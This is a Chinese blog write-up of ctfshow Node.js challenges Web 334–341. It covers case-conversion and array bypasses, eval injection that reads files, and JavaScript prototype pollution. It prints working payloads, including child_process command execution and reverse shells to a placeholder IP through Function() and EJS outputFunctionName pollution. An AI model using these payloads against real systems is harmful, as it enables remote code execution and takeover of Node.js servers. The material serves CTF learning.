@@ -1,0 +1,153 @@
+{
+  "title": "ctfshow的nodjs专题",
+  "date": "2025-02-27T01:18:23+08:00",
+  "lastmod": "2025-05-07T23:44:40+08:00",
+  "draft": false,
+  "url": "/2025/02/27/ctfshow的nodjs专题/",
+  "wordpress_id": 314,
+  "wordpress_source": "https://sun1028.top/2025/02/27/ctfshow%e7%9a%84nodjs%e4%b8%93%e9%a2%98/",
+  "description": "Web 334 下载附件，提示了，以zip格式解压缩，得到俩源码 //user.jsmodule.export […]",
+  "categories": [
+    "Web"
+  ],
+  "tags": []
+}
+
+<h2 class="wp-block-heading">Web 334</h2>
+<p class="wp-block-paragraph">下载附件，提示了，以zip格式解压缩，得到俩源码</p>
+<pre class="wp-block-preformatted">//user.js<br/>module.exports = {<br/>  items: [<br/>    {username: 'CTFSHOW', password: '123456'}<br/>  ]<br/>};</pre>
+<pre class="wp-block-preformatted">//login.js<br/>var express = require('express');<br/>var router = express.Router();<br/>var users = require('../modules/user').items;<br/> <br/>var findUser = function(name, password){<br/>  return users.find(function(item){<br/>    return name!=='CTFSHOW' &amp;&amp; item.username === name.toUpperCase() &amp;&amp; item.password === password;<br/>  });<br/>};<br/>​<br/>/* GET home page. */<br/>router.post('/', function(req, res, next) {<br/>  res.type('html');<br/>  var flag='flag_here';<br/>  var sess = req.session;<br/>  var user = findUser(req.body.username, req.body.password);<br/> <br/>  if(user){<br/>    req.session.regenerate(function(err) {<br/>      if(err){<br/>        return res.json({ret_code: 2, ret_msg: '登录失败'});        <br/>      }<br/>       <br/>      req.session.loginUser = user.username;<br/>      res.json({ret_code: 0, ret_msg: '登录成功',ret_flag:flag});              <br/>    });<br/>  }else{<br/>    res.json({ret_code: 1, ret_msg: '账号或密码错误'});<br/>  }  <br/>  <br/>});<br/>​<br/>module.exports = router;<br/>​</pre>
+<p class="wp-block-paragraph">审计一下，用户名CTFSHOW密码123456</p>
+<p class="wp-block-paragraph">toUpperCase()可以看到这个函数，对username做了什么东西，查一查这个函数</p>
+<pre class="wp-block-preformatted">toUpperCase()：<br/>在 JavaScript 里，`toUpperCase()` 同样是 `String` 对象的一个方法，用于将字符串转换为大写形式，返回转换后的新字符串，原字符串保持不变</pre>
+<p class="wp-block-paragraph">不允许大写，但是账号还得是那个，但是有那个函数</p>
+<p class="wp-block-paragraph">这么一来直接输入小写就行了呗</p>
+<pre class="wp-block-preformatted">username：ctfshow<br/>password：123456</pre>
+<h2 class="wp-block-heading">Web 335</h2>
+<p class="wp-block-paragraph">查看源代码，发现</p>
+<pre class="wp-block-preformatted">&lt;!-- /?eval= --&gt;</pre>
+<p class="wp-block-paragraph">传参？测试一下?eval=111，有回显</p>
+<p class="wp-block-paragraph">因为考的是nodjs嘛，就去查相关资料，内部有fs模块，去执行命令，那就用这个去调用fs模块去查，前提得用nodjs的代码语句吧</p>
+<pre class="wp-block-preformatted">?eval=require('fs').readdirSync('.')</pre>
+<h3 class="wp-block-heading">详细解释</h3>
+<h4 class="wp-block-heading">1. <code>require('fs')</code></h4>
+<ul class="wp-block-list">
+<li><code>require</code> 是 Node.js 中用于引入模块的函数。在 Node.js 里，模块是代码组织和复用的基本单位。</li>
+<li><code>'fs'</code> 指的是 Node.js 的内置 <code>fs</code> 模块，该模块提供了与文件系统进行交互的功能，例如文件的读取、写入、删除以及目录的操作等。</li>
+<li>所以 <code>require('fs')</code> 的作用是引入 <code>fs</code> 模块，从而可以使用该模块提供的各种方法。</li>
+</ul>
+<h4 class="wp-block-heading">2. <code>readdirSync</code></h4>
+<ul class="wp-block-list">
+<li><code>readdirSync</code> 是 <code>fs</code> 模块提供的一个同步方法。同步方法意味着在执行该方法时，程序会暂停执行，直到该方法完成操作并返回结果，才会继续执行后续代码。</li>
+<li><code>readdirSync</code> 方法用于读取指定目录下的所有文件和文件夹的名称。</li>
+</ul>
+<h4 class="wp-block-heading">3. <code>'.'</code></h4>
+<ul class="wp-block-list">
+<li><code>'.'</code> 代表当前工作目录，也就是 Node.js 脚本当前所在的目录。如果想要读取其他目录，可以传入相应的路径，比如 <code>'./test'</code> 表示当前目录下的 <code>test</code> 子目录</li>
+</ul>
+<pre class="wp-block-preformatted">?eval=require('fs').readFileSync('fl00g.txt')</pre>
+<h4 class="wp-block-heading"><code>readFileSync</code></h4>
+<p class="wp-block-paragraph">这是 <code>fs</code> 模块中的一个同步方法，它的作用是读取指定文件的内容</p>
+<pre class="wp-block-preformatted">其他payload：<br/>?eval=require('child_process').execSync('cat f*')<br/>//使用这个child_process类里面的execSync方法</pre>
+<h2 class="wp-block-heading">Web 336</h2>
+<p class="wp-block-paragraph">还是查看源码，发现一样的</p>
+<pre class="wp-block-preformatted">&lt;!-- /?eval= --&gt;</pre>
+<p class="wp-block-paragraph">试试原来的payload一样适用，只是文件名更改了一下</p>
+<h2 class="wp-block-heading">Web 337</h2>
+<pre class="wp-block-preformatted">给了这个<br/>var express = require('express');<br/>var router = express.Router();<br/>var crypto = require('crypto');<br/><br/>function md5(s) {<br/>  return crypto.createHash('md5')<br/>    .update(s)<br/>    .digest('hex');<br/>}<br/><br/>/* GET home page. */<br/>router.get('/', function(req, res, next) {<br/>  res.type('html');<br/>  var flag='xxxxxxx';<br/>  var a = req.query.a;<br/>  var b = req.query.b;<br/>  if(a &amp;&amp; b &amp;&amp; a.length===b.length &amp;&amp; a!==b &amp;&amp; md5(a+flag)===md5(b+flag)){<br/>  	res.end(flag);<br/>  }else{<br/>  	res.render('index',{ msg: 'tql'});<br/>  }<br/>  <br/>});<br/><br/>module.exports = router;</pre>
+<p class="wp-block-paragraph">查看源代码，仍然是那个eval</p>
+<p class="wp-block-paragraph">题目给的估计就是源代码了，审一下</p>
+<p class="wp-block-paragraph">就是通过get传参，传a和b的值，然后有一个检测，要求a和b的长度得相等，其次a和b的值不相等，最后要求a+flag和b+flag的哈希值要相等，才能输出flag</p>
+<p class="wp-block-paragraph">一下就想到了php里面的数组绕过，应该通用吧，测试一下</p>
+<p class="wp-block-paragraph">数组绕过</p>
+<pre class="wp-block-preformatted">?a[]=1&amp;b[]=1</pre>
+<p class="wp-block-paragraph">好嘛，直接出解了，有点意外的</p>
+<h2 class="wp-block-heading">Web 338</h2>
+<p class="wp-block-paragraph">这是道原型链的题吧，很早以前看到过类似的，所以解释一下</p>
+<p class="wp-block-paragraph">在JavaScript中，每个函数都有一个特殊的属性叫做原型（prototype）。原型是一个对象，它包含了可以被该函数的所有实例共享的属性和方法</p>
+<p class="wp-block-paragraph">当我们创建一个函数时，JavaScript会自动为该函数创建一个原型对象，并将其分配给该函数的 prototype 属性。这个原型对象包含了一些默认的属性和方法，比如 <code>constructor</code>，它指向该函数本身</p>
+<h3 class="wp-block-heading">原型链污染</h3>
+<p class="wp-block-paragraph">首先知道<code>prototype</code>和<code>__proto__</code>分别是什么</p>
+<h4 class="wp-block-heading"><code>__proto__</code> 属性</h4>
+<p class="wp-block-paragraph"><code>__proto__</code> 是一个非标准的属性，它提供了对对象内部 <code>[[Prototype]]</code> 属性的访问。也就是说，通过 <code>__proto__</code> 属性，我们可以直接获取或设置一个对象的原型对象</p>
+<h4 class="wp-block-heading"><code>prototype</code></h4>
+<p class="wp-block-paragraph">JavaScript 是一种基于原型的编程语言，它没有传统的类继承机制，但可以通过 <code>prototype</code> 实现类似的继承效果，允许对象继承其他对象的属性和方法</p>
+<p class="wp-block-paragraph">在javascript当中我们要定义一个类时，就需要用定义构造函数的形式去定义</p>
+<pre class="wp-block-preformatted">function Foo(){<br/>	this.bar = 1<br/>}<br/>new Foo()</pre>
+<p class="wp-block-paragraph">Foo函数的内容,就是Foo类的构造函数,而this.bar就是Foo类的一个属性.一个类必然有一些方法,类似属性this.bar,我们也可以将方法定义在构造函数的内部</p>
+<pre class="wp-block-preformatted">function Foo() {<br/>	this.bar = 1<br/>    this.show = function() {<br/>    	console.log(this.bar)<br/>    }<br/>}<br/><br/>(new Foo()).show()</pre>
+<p class="wp-block-paragraph">定了这个方法，但是问题是这样相当于是绑定到了对象上，而不是在原型内部</p>
+<pre class="wp-block-preformatted">function Foo(){<br/>	this.bar = 1<br/>}<br/>Foo.prototype.show = function show() {<br/>	console.log(this.bar)<br/>}<br/>let foo = new Foo()<br/>foo.show()</pre>
+<p class="wp-block-paragraph">可以把prototype理解为附加的一个属性，相当于每个实例化后的foo类都能包含其所有的属性和方法，就不用那个一次次的去定义了</p>
+<p class="wp-block-paragraph">所以</p>
+<pre class="wp-block-preformatted">foo.__proto__ = Foo.prototype<br/>//一个对象的__proto__属性,指向这个对象所在类的prototype属性</pre>
+<p class="wp-block-paragraph">这样就是通过<code>__proto__</code>去访问Foo的原型了，也是做到了继承</p>
+<h3 class="wp-block-heading">javascript原型链继承</h3>
+<pre class="wp-block-preformatted">function Father(){<br/>	this.first_name = "Donald"<br/>	this.last_name = "Trump"<br/>	<br/>}<br/>function Son(){<br/>	this.first_name = "Melania"<br/>	<br/>}<br/><br/>Son.prototype = new Father()<br/><br/>let son = new Son()<br/>console.log(`Name: ${son.first_name} ${son.last_name}`)</pre>
+<p class="wp-block-paragraph">这样就做了继承了，Son继承了Father的所有属性和方法，javascript引擎中，在调用输出的时候会现在Son中寻找last_name，若找不到就去<code>Son.__proto__</code>中找，找不到就会一级一级的继承去找，这边我们将它和father做了继承，所以会找到last_name并输出，但是要注意的是，first_name会输出son里面的，因为构造函数的调用顺序，在创建Son实例时，会覆盖掉从Father继承来的同名的属性</p>
+<p class="wp-block-paragraph">这边还有一个特点，是对于原型链继承的：这种原型继承方式会让所有 <code>Son</code> 实例共享 <code>Father</code> 实例的属性。如果修改了某个 <code>Son</code> 实例的原型属性，会影响到其他 <code>Son</code> 实例</p>
+<p class="wp-block-paragraph">举个例子：</p>
+<pre class="wp-block-preformatted">function Father() {<br/>    this.first_name = "Donald";<br/>    this.last_name = "Trump";<br/>}<br/><br/>function Son() {<br/>    this.first_name = "Melania";<br/>}<br/><br/>// 设置 Son 的原型为 Father 的一个实例<br/>Son.prototype = new Father();<br/><br/>// 创建两个 Son 实例<br/>let son1 = new Son();<br/>let son2 = new Son();<br/><br/>// 修改 son1 的原型属性（这里以修改 last_name 为例）<br/>son1.__proto__.last_name = "NewLastname";<br/><br/>// 查看 son2 的 last_name 属性<br/>console.log(son2.last_name); // 输出: NewLastname</pre>
+<p class="wp-block-paragraph">这边修改了Son1的原型属性，就会影响到Son2的属性</p>
+<p class="wp-block-paragraph">原型链污染就是利用的这个特点，通过修改原型属性，就会影响其他类</p>
+<h3 class="wp-block-heading">什么情况下才会有污染</h3>
+<p class="wp-block-paragraph">就找我们能控制的就行吧</p>
+<p class="wp-block-paragraph">举个例子：</p>
+<pre class="wp-block-preformatted">function merge(target,source){<br/>	for(let key in source){<br/>		if (key in source &amp;&amp; key in target){<br/>			merge(target[key],source[key])<br/>		}else{<br/>			target[key] = source[key]<br/>		}<br/>	}<br/>}<br/>let o1 = {}<br/>let o2 = {a: 1, "__proto__": {b:2}}<br/>merge(o1,o2)<br/>console.log(o1.a,o2.b)<br/>o3 = {}<br/>console.log(o3.b)</pre>
+<p class="wp-block-paragraph"><code>merge</code>该函数用于递归合并两个对象。如果 <code>source</code> 和 <code>target</code> 有相同属性名且对应值都是非 <code>null</code> 对象，则递归合并这两个子对象；否则直接将 <code>source</code> 的属性值赋给 <code>target</code> 对应属性</p>
+<p class="wp-block-paragraph"><code>o1</code> 是一个空对象。</p>
+<p class="wp-block-paragraph"><code>o2</code> 是一个具有属性 <code>a</code> 值为 <code>1</code> 的对象，同时通过 <code>__proto__</code> 显式设置其原型对象，原型对象包含属性 <code>b</code>，值为 <code>2</code></p>
+<p class="wp-block-paragraph"><code>merge</code> 函数开始遍历 <code>o2</code> 的可枚举属性。</p>
+<p class="wp-block-paragraph"><code>o2</code> 有两个可枚举属性：<code>a</code> 和 <code>__proto__</code>。</p>
+<p class="wp-block-paragraph">对于属性 <code>a</code>，<code>o1</code> 中没有该属性，所以 <code>o1.a</code> 会被赋值为 <code>1</code>。</p>
+<p class="wp-block-paragraph">对于属性 <code>__proto__</code>，它也是一个可枚举属性（虽然 <code>__proto__</code> 用于设置原型，但在这里作为普通属性被遍历），<code>o1</code> 中没有 <code>__proto__</code> 属性，所以 <code>o1.__proto__</code> 会被赋值为 <code>{b: 2}</code>，也就是 <code>o1</code> 的原型被修改为包含属性 <code>b</code> 的对象。</p>
+<p class="wp-block-paragraph"><code>o1.a</code>：由于 <code>merge</code> 操作将 <code>o2.a</code> 的值 <code>1</code> 赋给了 <code>o1.a</code>，所以 <code>o1.a</code> 输出为 <code>1</code>。</p>
+<p class="wp-block-paragraph"><code>o2.b</code>：<code>b</code> 是 <code>o2</code> 原型对象上的属性，通过原型链查找可以访问到，所以 <code>o2.b</code> 输出为 <code>2</code></p>
+<p class="wp-block-paragraph"><code>o3</code> 是一个新创建的空对象，它没有经过任何原型修改操作，其原型是默认的 <code>Object.prototype</code>，不包含属性 <code>b</code>。</p>
+<p class="wp-block-paragraph">所以 <code>o3.b</code> 输出为 <code>undefined</code></p>
+<p class="wp-block-paragraph">合并了但是并没有污染</p>
+<p class="wp-block-paragraph">这是因为,我们用javascript创建o2的过程(let o2 = {a: 1,“<strong>proto</strong>”:{b:2}})中,<code>__proto__</code>已经代表了o2的原型,此时遍历o2所有的键名,拿到的是[a,b],<code>__proto__</code>并不是一个key,自然也不会修改object的原型</p>
+<pre class="wp-block-preformatted">function merge(target, source) {<br/>    for (let key in source) {<br/>        if (key in source &amp;&amp; key in target) {<br/>            if (typeof source[key] === 'object' &amp;&amp; source[key]!== null &amp;&amp; typeof target[key] === 'object' &amp;&amp; target[key]!== null) {<br/>                merge(target[key], source[key]);<br/>            } else {<br/>                target[key] = source[key];<br/>            }<br/>        } else {<br/>            target[key] = source[key];<br/>        }<br/>    }<br/>}<br/><br/>let o1 = {};<br/>let o2 = { a: 1 };<br/>// 直接修改 o2 的原型<br/>Object.setPrototypeOf(o2, { b: 2 });<br/>merge(o1, o2);<br/>console.log(o1.a, o1.b); <br/><br/>let o3 = {};<br/>console.log(o3.b); </pre>
+<p class="wp-block-paragraph">o3这样也就有了b属性，说明Object已经被污染</p>
+<p class="wp-block-paragraph">所以是直接影响到了object，所以o3才会有b2的属性</p>
+<p class="wp-block-paragraph">这些了解了之后，我们回到题目，看看源码，一堆文件，就找函数和flag位置就行，还是先看路由文件</p>
+<pre class="wp-block-preformatted">/login.js<br/>var express = require('express');<br/>var router = express.Router();<br/>var utils = require('../utils/common');<br/><br/><br/><br/>/* GET home page.  */<br/>router.post('/', require('body-parser').json(),function(req, res, next) {<br/>  res.type('html');<br/>  var flag='flag_here';<br/>  var secert = {};<br/>  var sess = req.session;<br/>  let user = {};<br/>  utils.copy(user,req.body);<br/>  if(secert.ctfshow==='36dboy'){<br/>    res.end(flag);<br/>  }else{<br/>    return res.json({ret_code: 2, ret_msg: '登录失败'+JSON.stringify(user)});  <br/>  }<br/>  <br/>  <br/>});<br/><br/>module.exports = router;</pre>
+<pre class="wp-block-preformatted">/common.js<br/><br/>module.exports = {<br/>  copy:copy<br/>};<br/><br/>function copy(object1, object2){<br/>    for (let key in object2) {<br/>        if (key in object2 &amp;&amp; key in object1) {<br/>            copy(object1[key], object2[key])<br/>        } else {<br/>            object1[key] = object2[key]<br/>        }<br/>    }<br/>  }</pre>
+<p class="wp-block-paragraph">/login中用到了copy函数，去找，最后是用secert类去检测的</p>
+<p class="wp-block-paragraph">/common.js里有这个copy函数</p>
+<p class="wp-block-paragraph">ctfshow===’36dboy’才能读到flag文件</p>
+<p class="wp-block-paragraph">这边利用copy方法进行原型链污染嘛，就是要让secert类的object多一个ctfshow=36dboy这个属性</p>
+<p class="wp-block-paragraph">通过<code>__proto__</code>去直接修改原型就可以，抓包改一下就行了</p>
+<pre class="wp-block-preformatted">{"username":"s","password":"s","__proto__":{"ctfshow":"36dboy"}}</pre>
+<h2 class="wp-block-heading">Web 339</h2>
+<pre class="wp-block-preformatted">/login.js<br/><br/><br/>var express = require('express');<br/>var router = express.Router();<br/>var utils = require('../utils/common');<br/><br/>function User(){<br/>  this.username='';<br/>  this.password='';<br/>}<br/>function normalUser(){<br/>  this.user<br/>}<br/><br/><br/>/* GET home page.  */<br/>router.post('/', require('body-parser').json(),function(req, res, next) {<br/>  res.type('html');<br/>  var flag='flag_here';<br/>  var secert = {};<br/>  var sess = req.session;<br/>  let user = {};<br/>  utils.copy(user,req.body);<br/>  if(secert.ctfshow===flag){<br/>    res.end(flag);<br/>  }else{<br/>    return res.json({ret_code: 2, ret_msg: '登录失败'+JSON.stringify(user)});  <br/>  }<br/>  <br/>  <br/>});<br/><br/>module.exports = router;</pre>
+<pre class="wp-block-preformatted">/common.js<br/><br/>module.exports = {<br/>  copy:copy<br/>};<br/><br/>function copy(object1, object2){<br/>    for (let key in object2) {<br/>        if (key in object2 &amp;&amp; key in object1) {<br/>            copy(object1[key], object2[key])<br/>        } else {<br/>            object1[key] = object2[key]<br/>        }<br/>    }<br/>  }</pre>
+<pre class="wp-block-preformatted">/api.js<br/><br/>var express = require('express');<br/>var router = express.Router();<br/>var utils = require('../utils/common');<br/><br/><br/><br/>/* GET home page.  */<br/>router.post('/', require('body-parser').json(),function(req, res, next) {<br/>  res.type('html');<br/>  res.render('api', { query: Function(query)(query)});<br/>   <br/>});<br/><br/>module.exports = router;</pre>
+<p class="wp-block-paragraph">一开始审还以为和上一题一样嘞，改个secert类的原型就可以，但是再一看</p>
+<pre class="wp-block-preformatted">secert.ctfshow===flag</pre>
+<p class="wp-block-paragraph">就没可能了，怎么可能让ctfshow等于flag呢</p>
+<p class="wp-block-paragraph">然后就看到aip.js当中，定义了query这个变量，而且未定义，也就是说我们可控</p>
+<p class="wp-block-paragraph">使用 <code>Function</code> 构造函数动态创建函数存在很大的安全风险，因为它可以执行任意 JavaScript 代码。如果 <code>query</code> 是用户输入的数据，攻击者可以通过构造恶意的 <code>query</code> 字符串来执行任意代码，从而实现远程代码执行攻击</p>
+<p class="wp-block-paragraph">思路这不就有了嘛，对query定义，通过<code>__proto__</code>去原型链污染，然后达到命令执行就OK了</p>
+<pre class="wp-block-preformatted">{"__proto__":{"query":"return global.process.mainModule.constructor._load('child_process').exec('bash -c \"bash -i &gt;&amp; /dev/tcp/公网ip/端口 0&gt;&amp;1\"')"}}</pre>
+<p class="wp-block-paragraph">这边用云服务器作连接的时候除了开放安全组和端口，还一定要关防火墙，别问我怎么知道的</p>
+<h2 class="wp-block-heading">Web 340</h2>
+<pre class="wp-block-preformatted">/api.js<br/>var express = require('express');<br/>var router = express.Router();<br/>var utils = require('../utils/common');<br/><br/><br/><br/>/* GET home page.  */<br/>router.post('/', require('body-parser').json(),function(req, res, next) {<br/>  res.type('html');<br/>  res.render('api', { query: Function(query)(query)});<br/>   <br/>});<br/><br/>module.exports = router;</pre>
+<pre class="wp-block-preformatted">/login.js<br/>var express = require('express');<br/>var router = express.Router();<br/>var utils = require('../utils/common');<br/><br/><br/><br/>/* GET home page.  */<br/>router.post('/', require('body-parser').json(),function(req, res, next) {<br/>  res.type('html');<br/>  var flag='flag_here';<br/>  var user = new function(){<br/>    this.userinfo = new function(){<br/>    this.isVIP = false;<br/>    this.isAdmin = false;<br/>    this.isAuthor = false;     <br/>    };<br/>  }<br/>  utils.copy(user.userinfo,req.body);<br/>  if(user.userinfo.isAdmin){<br/>   res.end(flag);<br/>  }else{<br/>   return res.json({ret_code: 2, ret_msg: '登录失败'});  <br/>  }<br/>  <br/>  <br/>});<br/><br/>module.exports = router;</pre>
+<pre class="wp-block-preformatted">/common.js<br/><br/><br/>module.exports = {<br/>  copy:copy<br/>};<br/><br/>function copy(object1, object2){<br/>    for (let key in object2) {<br/>        if (key in object2 &amp;&amp; key in object1) {<br/>            copy(object1[key], object2[key])<br/>        } else {<br/>            object1[key] = object2[key]<br/>        }<br/>    }<br/>  }</pre>
+<p class="wp-block-paragraph">这边是/login.js发生了变化，变成了<code>utils.copy(user.userinfo,req.body);</code></p>
+<p class="wp-block-paragraph">可以看到，当我们嵌套两层<code>__proto__</code>时，不管是user对象还是user.userinfo对象都存在query属性，并成功被赋值。而如果我们将payload改为： payload = JSON.parse(‘{“<code>__proto__</code>“:{“query”:true}}’) 时，再运行代码会发现user.userinfo.query属性存在，但user.query为undefined</p>
+<p class="wp-block-paragraph">也就是说，我们需要污染到object，就得两层才可以，即userinfo的上层是user，user的上层才是object</p>
+<pre class="wp-block-preformatted">{"__proto__":{"__proto__":{"query":"return global.process.mainModule.constructor._load('child_process').exec('bash -c \"bash -i &gt;&amp; /dev/tcp/ip/端口 0&gt;&amp;1\"')"}}}</pre>
+<figure class="wp-block-image size-full"><div class="fancybox-wrapper lazyload-container-unload" data-fancybox="post-images" href="/wp-content/uploads/2025/02/image-20250220122929501.png"><img alt="" class="wp-image-315" data-original="/wp-content/uploads/2025/02/image-20250220122929501.png" decoding="async" height="473" loading="lazy" sizes="auto, (max-width: 675px) 100vw, 675px" src="/wp-content/uploads/2025/02/image-20250220122929501.png" width="675"/></div></figure>
+<h2 class="wp-block-heading">Web 341</h2>
+<pre class="wp-block-preformatted">/app.js<br/>var createError = require('http-errors');<br/>var express = require('express');<br/>var ejs = require('ejs');<br/>var path = require('path');<br/>var cookieParser = require('cookie-parser');<br/>var logger = require('morgan');<br/>var session = require('express-session');<br/>var FileStore = require('session-file-store')(session);<br/><br/>var indexRouter = require('./routes/index');<br/>var loginRouter = require('./routes/login');<br/><br/>var app = express();<br/><br/>//session<br/>var identityKey = 'auth';<br/> <br/>app.use(session({<br/>  name: identityKey,<br/>  secret: 'ctfshow_session_secret', <br/>  store: new FileStore(), <br/>  saveUninitialized: false, <br/>  resave: false,<br/>  cookie: {<br/>    maxAge: 60 * 60 * 1000 // 有效期，单位是毫秒<br/>  }<br/>}));<br/><br/>// view engine setup<br/>app.set('views', path.join(__dirname, 'views'));<br/>app.engine('html', require('ejs').__express); <br/>app.set('view engine', 'html');<br/><br/>app.use(logger('dev'));<br/>app.use(express.json());<br/>app.use(express.urlencoded({ extended: false }));<br/>app.use(cookieParser());<br/>app.use(express.static(path.join(__dirname, 'public')));<br/><br/>app.use('/', indexRouter);<br/>app.use('/login', loginRouter);<br/><br/>// catch 404 and forward to error handler<br/>app.use(function(req, res, next) {<br/>  next(createError(404));<br/>});<br/><br/>// error handler<br/>app.use(function(err, req, res, next) {<br/>  // set locals, only providing error in development<br/>  res.locals.message = err.message;<br/>  res.locals.error = req.app.get('env') === 'development' ? err : {};<br/><br/>  // render the error page<br/>  res.status(err.status || 500);<br/>  //res.render('error',{msg:err.message});<br/>  res.render('error');<br/>});<br/><br/>module.exports = app;</pre>
+<p class="wp-block-paragraph">这边使的是ejs模版</p>
+<pre class="wp-block-preformatted">/login.js<br/>var express = require('express');<br/>var router = express.Router();<br/>var utils = require('../utils/common');<br/><br/><br/><br/>/* GET home page.  */<br/>router.post('/', require('body-parser').json(),function(req, res, next) {<br/>  res.type('html');<br/>  var user = new function(){<br/>    this.userinfo = new function(){<br/>    this.isVIP = false;<br/>    this.isAdmin = false;<br/>    this.isAuthor = false;     <br/>    };<br/>  };<br/>  utils.copy(user.userinfo,req.body);<br/>  if(user.userinfo.isAdmin){<br/>    return res.json({ret_code: 0, ret_msg: '登录成功'});  <br/>  }else{<br/>    return res.json({ret_code: 2, ret_msg: '登录失败'});  <br/>  }<br/>  <br/>});<br/><br/>module.exports = router;</pre>
+<pre class="wp-block-preformatted">/common.js<br/><br/><br/>module.exports = {<br/>  copy:copy<br/>};<br/><br/>function copy(object1, object2){<br/>    for (let key in object2) {<br/>        if (key in object2 &amp;&amp; key in object1) {<br/>            copy(object1[key], object2[key])<br/>        } else {<br/>            object1[key] = object2[key]<br/>        }<br/>    }<br/>  }</pre>
+<p class="wp-block-paragraph">使用的是ejs模版，直接去写一个RCE</p>
+<pre class="wp-block-preformatted">{"__proto__":{"__proto__":{"outputFunctionName":"_llama1;global.process.mainModule.require('child_process').exec('bash -c \"bash -i &gt;&amp; /dev/tcp/ip/端口 0&gt;&amp;1\"');var _llama2"}}}</pre>
+<p class="wp-block-paragraph">解释一下payload：</p>
+<pre class="wp-block-preformatted">outputFunctionName 通常和 EJS（Embedded JavaScript）模板引擎相关。在 EJS 内部处理模板渲染时，会用到 outputFunctionName 来指定用于生成最终输出的函数名<br/>_llama1; 和 var _llama2：这部分代码在整个恶意逻辑中并没有实际的危害，_llama1; 只是一个占位符或者随意编写的变量引用，而 var _llama2 是声明一个变量，主要是为了让代码语法上看起来更合理，起到混淆的作用。<br/>global.process.mainModule.require('child_process').exec(...)：这是核心的恶意代码部分。在 Node.js 环境中，global 是全局对象，process.mainModule.require 用于引入模块，这里引入了 child_process 模块。exec 方法用于执行一个 shell 命令。<br/>bash -c \"bash -i &gt;&amp; /dev/tcp/ip/端口 0&gt;&amp;1\"：这是一个典型的反弹 shell 命令。bash -i 表示启动一个交互式的 bash shell，&gt;&amp; /dev/tcp/ip/端口 表示将标准输出和标准错误输出重定向到指定的 IP 地址和端口的 TCP 连接上，0&gt;&amp;1 表示将标准输入也重定向到该连接。这样，攻击者就可以在监听该 IP 和端口的机器上获取目标系统的 shell 权限，进而执行任意命令</pre>
+<p class="wp-block-paragraph">就是利用ejs模版里的东西去构造函数，达到命令执行的效果</p>
+
